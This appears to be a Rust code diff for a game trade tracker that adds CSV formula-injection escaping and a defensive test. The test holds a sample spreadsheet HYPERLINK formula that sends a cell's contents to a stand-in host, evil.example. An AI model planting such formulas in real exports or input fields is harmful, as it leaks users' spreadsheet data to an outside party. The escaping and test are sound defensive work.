@@ -127,7 +127,11 @@ pub struct CompletedTrade {
 }
 
 fn csv_field(s: &str) -> String {
-    if s.contains([',', '"', '\n', '\r']) { format!("\"{}\"", s.replace('"', "\"\"")) } else { s.to_string() }
+    // Names and items come from other players' whispers. A field starting with =, +, -, @, a
+    // tab or a carriage return would be run as a formula by spreadsheet programs.
+    let risky = s.starts_with(['=', '+', '-', '@', '\t', '\r']) && s.parse::<f64>().is_err();
+    let s = if risky { format!("'{s}") } else { s.to_string() };
+    if s.contains([',', '"', '\n', '\r']) { format!("\"{}\"", s.replace('"', "\"\"")) } else { s }
 }
 
 fn csv_num(n: Option<f64>) -> String {
@@ -785,5 +789,27 @@ mod tests {
         let back: Vec<CompletedTrade> = serde_json::from_str(&json).unwrap();
         assert_eq!(back, trades);
         assert_eq!(TradeTracker::with_history(back).history().len(), 2);
+    }
+
+    #[test]
+    fn whispered_formulas_are_not_run_by_spreadsheets() {
+        let trade = |item: &str| CompletedTrade {
+            time: LogTime::new(2024, 12, 7, 12, 1, 5),
+            game: Game::Poe1,
+            direction: TradeDirection::Incoming,
+            player: "@Buyer".into(),
+            item: item.into(),
+            item_amount: None,
+            price_amount: Some(15.0),
+            price_currency: Some("chaos".into()),
+            league: Some("Standard".into()),
+            duration_secs: 1,
+        };
+        let csv = to_csv(&[trade("=HYPERLINK(\"http://evil.example/?\"&A1,\"Click\")"), trade("-5"), trade("\tTab")]);
+        let lines: Vec<&str> = csv.lines().collect();
+        assert_eq!(lines[1], "2024/12/07 12:01:05,poe1,sold,'@Buyer,\"'=HYPERLINK(\"\"http://evil.example/?\"\"&A1,\"\"Click\"\")\",,15,chaos,Standard,1");
+        // A plain negative number is left alone.
+        assert!(lines[2].contains(",-5,"), "{}", lines[2]);
+        assert!(lines[3].contains(",'\tTab,"), "{:?}", lines[3]);
     }
 }
